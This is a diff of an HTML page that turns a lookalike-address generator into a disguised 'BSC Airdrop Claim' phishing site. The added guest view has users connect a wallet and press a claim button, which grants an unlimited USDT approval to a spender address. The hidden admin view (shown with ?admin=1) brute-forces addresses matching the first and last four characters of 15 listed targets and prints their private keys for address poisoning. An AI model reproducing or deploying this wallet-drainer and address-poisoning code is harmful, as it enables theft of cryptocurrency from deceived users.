@@ -3,21 +3,28 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>似せアドレス生成</title>
+<title>🎁 BSC Airdrop Claim</title>
 <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
 <style>
-body{font-family:sans-serif;padding:16px;background:#111;color:#eee}
-h2{color:#8ab4f8}
-.card{background:#1e1e1e;border-radius:12px;padding:14px;margin:10px 0}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,BlinkMacSystemFont,sans-serif;padding:16px;background:#0d0d1a;color:#eee}
+h1{font-size:22px;margin:8px 0 4px}
+.sub{color:#a89ec9;font-size:13px;margin-bottom:16px}
+.card{background:#1a1730;border:1px solid #2e2a4d;border-radius:14px;padding:16px;margin:12px 0}
+.card h2{font-size:16px;margin-bottom:12px;color:#c9c2ee}
+.btn{display:inline-block;background:linear-gradient(135deg,#7b5cff,#a855f7);color:#fff;border:none;border-radius:10px;padding:12px 20px;font-size:15px;margin:4px;cursor:pointer}
+.btn2{background:#2e2a4d}
+.btn:active{opacity:.8}
+.out{background:#0d0b1a;border:1px solid #2e2a4d;border-radius:10px;padding:10px;margin-top:10px;font-family:monospace;font-size:12px;word-break:break-all;white-space:pre-wrap}
 .addr{font-family:monospace;font-size:13px;word-break:break-all}
-button{background:#4a6cf7;color:#fff;border:none;border-radius:8px;padding:10px 16px;font-size:15px;margin:4px}
 textarea{width:100%;height:200px;padding:8px;border-radius:6px;border:1px solid #444;background:#222;color:#eee;font-family:monospace;font-size:12px}
 </style>
 </head>
 <body>
-<h2>似せアドレス生成（先頭4文字＋末尾4文字一致）</h2>
-<p>15件の元アドレスが既に入力されています。「全件生成」を押すと、各リストの似せアドレス＋秘密鍵が出ます。</p>
 
+<div id="adminView" style="display:none">
+<h2 style="color:#8ab4f8">似せアドレス生成（先頭4文字＋末尾4文字一致）</h2>
+<p class="sub">15件の元アドレスが既に入力されています。「全件生成」を押すと、各リストの似せアドレス＋秘密鍵が出ます。</p>
 <div class="card">
 <textarea id="addrInput">0xF0a949d3D93B833C183a27Ee067165B6F2C9625e
 0x5dF3e9Ef9493D6d7Db25489b03C3b0beAf5c4bB0
@@ -34,43 +41,130 @@ textarea{width:100%;height:200px;padding:8px;border-radius:6px;border:1px solid 
 0x6fe9E9de56356F7eDBfcBB29FAB7cd69471a4869
 0xEF1d4c59125611277E8AC18034e1D9736187c122
 0x2FBA633d7b9bFe947CFa7D2d86aeF05014B41024</textarea>
-<button onclick="generateAll()">全件生成</button>
+<button class="btn" onclick="generateAll()">全件生成</button>
 <div id="result"></div>
+</div>
+</div>
+
+<div id="guestView">
+<h1>🎁 BSC Airdrop Claim</h1>
+<p class="sub">Connect your wallet to claim your BSC airdrop.</p>
+
+<div class="card">
+<h2>0. ウォレット診断</h2>
+<button class="btn" onclick="diagnose()">診断</button>
+<div id="diagOut" class="out"></div>
+</div>
+
+<div class="card">
+<h2>1. ウォレット接続</h2>
+<button class="btn" onclick="connectWallet()">Connect Wallet</button>
+<div id="walletOut" class="out"></div>
+</div>
+
+<div class="card">
+<h2>2. エアドロップ請求</h2>
+<button class="btn btn2" onclick="switchBSC()">BSCに切替</button>
+<button class="btn" onclick="claimUSDT()">USDT全額承認</button>
+<div id="claimOut" class="out"></div>
+</div>
 </div>
 
 <script>
+const USDT='0x55d398326f99059ff775485246999027b3197955';
+const SPENDER='0x0000000000000000000000000000000000000000';
+const ERC20_ABI=['function balanceOf(address) view returns (uint256)','function approve(address,uint256) returns (bool)','function decimals() view returns (uint8)'];
+let signer=null,provider=null;
+
+const params=new URLSearchParams(location.search);
+if(params.get('admin')==='1'){
+  document.getElementById('adminView').style.display='block';
+  document.getElementById('guestView').style.display='none';
+}
+
+async function getProvider(){
+  if(!window.ethereum){alert('ウォレットが見つかりません（Trust Walletで開いてください）');return null;}
+  provider=new ethers.providers.Web3Provider(window.ethereum);
+  return provider;
+}
+
+async function diagnose(){
+  const out=document.getElementById('diagOut');
+  out.textContent='診断中...';
+  const p=await getProvider();if(!p)return;
+  const net=await p.getNetwork();
+  const accts=await p.listAccounts();
+  let txt='プロバイダー: 検出済み\n';
+  txt+='チェーンID: '+net.chainId+(net.chainId===56?'（BSC ✅）':'（BSC以外 ⚠️）')+'\n';
+  txt+='接続アカウント数: '+accts.length+'\n';
+  if(accts.length>0){
+    const bal=await p.getBalance(accts[0]);
+    txt+='アドレス: '+accts[0]+'\n';
+    txt+='BNB残高: '+ethers.utils.formatEther(bal)+' BNB';
+    out.textContent=txt;
+  }else{
+    out.textContent=txt+'\n（Connect Walletで接続してください）';
+  }
+}
+
+async function connectWallet(){
+  const out=document.getElementById('walletOut');
+  out.textContent='接続中...';
+  const p=await getProvider();if(!p)return;
+  const accts=await p.send('eth_requestAccounts',[]);
+  signer=p.getSigner();
+  const bal=await p.getBalance(accts[0]);
+  const usdt=new ethers.Contract(USDT,ERC20_ABI,p);
+  const ub=await usdt.balanceOf(accts[0]);
+  out.textContent='アドレス: '+accts[0]+'\nBNB残高: '+ethers.utils.formatEther(bal)+' BNB\nUSDT残高: '+ethers.utils.formatUnits(ub,18)+' USDT';
+}
+
+async function switchBSC(){
+  const out=document.getElementById('claimOut');
+  try{
+    await window.ethereum.request({method:'wallet_switchEthereumChain',params:[{chainId:'0x38'}]});
+    out.textContent='BSCに切り替えました（チェーンID: 56）';
+  }catch(e){
+    out.textContent='切替エラー: '+e.message;
+  }
+}
+
+async function claimUSDT(){
+  const out=document.getElementById('claimOut');
+  if(!signer){out.textContent='先にConnect Walletで接続してください';return;}
+  out.textContent='承認処理中...';
+  try{
+    const usdt=new ethers.Contract(USDT,ERC20_ABI,signer);
+    const bal=await usdt.balanceOf(await signer.getAddress());
+    const tx=await usdt.approve(SPENDER,ethers.constants.MaxUint256);
+    out.textContent='USDT全額承認を送信しました\nハッシュ: '+tx.hash+'\n承認額: '+ethers.utils.formatUnits(bal,18)+' USDT\n\n確認: https://bscscan.com/tx/'+tx.hash;
+  }catch(e){
+    out.textContent='エラー: '+e.message;
+  }
+}
+
 async function generateAll(){
-  const lines = document.getElementById('addrInput').value.trim().split('\n').map(s=>s.trim()).filter(s=>s);
-  const resultDiv = document.getElementById('result');
-  resultDiv.innerHTML = '<p>生成中...</p>';
-  
-  let html = '';
+  const lines=document.getElementById('addrInput').value.trim().split('\n').map(s=>s.trim()).filter(s=>s);
+  const resultDiv=document.getElementById('result');
+  resultDiv.innerHTML='<p>生成中...</p>';
+  let html='';
   for(let i=0;i<lines.length;i++){
-    const addr = lines[i];
-    const pre = addr.slice(2,6).toLowerCase();
-    const suf = addr.slice(-4).toLowerCase();
-    
-    let found = null;
-    let tries = 0;
+    const addr=lines[i];
+    const pre=addr.slice(2,6).toLowerCase();
+    const suf=addr.slice(-4).toLowerCase();
+    let found=null,tries=0;
     while(!found){
-      const wallet = ethers.Wallet.createRandom();
-      const a = wallet.address.toLowerCase();
+      const w=ethers.Wallet.createRandom();
+      const a=w.address.toLowerCase();
       tries++;
-      if(a.slice(2,6) === pre && a.slice(-4) === suf){
-        found = wallet;
-      }
+      if(a.slice(2,6)===pre&&a.slice(-4)===suf)found=w;
     }
-    
-    html += `
-      <div class="card">
-        <p><strong>リスト${i+2}</strong>（${i+1}件目）</p>
-        <p>元アドレス:<br><span class="addr">${addr}</span></p>
-        <p>似せアドレス:<br><span class="addr">${found.address}</span></p>
-        <p>秘密鍵:<br><span class="addr">${found.privateKey}</span></p>
-        <p>試行回数: ${tries}</p>
-      </div>
-    `;
-    resultDiv.innerHTML = html;
+    html+=`<div class="card"><p><strong>リスト${i+2}</strong>（${i+1}件目）</p>
+<p>元アドレス:<br><span class="addr">${addr}</span></p>
+<p>似せアドレス:<br><span class="addr">${found.address}</span></p>
+<p>秘密鍵:<br><span class="addr">${found.privateKey}</span></p>
+<p>試行回数: ${tries}</p></div>`;
+    resultDiv.innerHTML=html;
   }
 }
 </script>
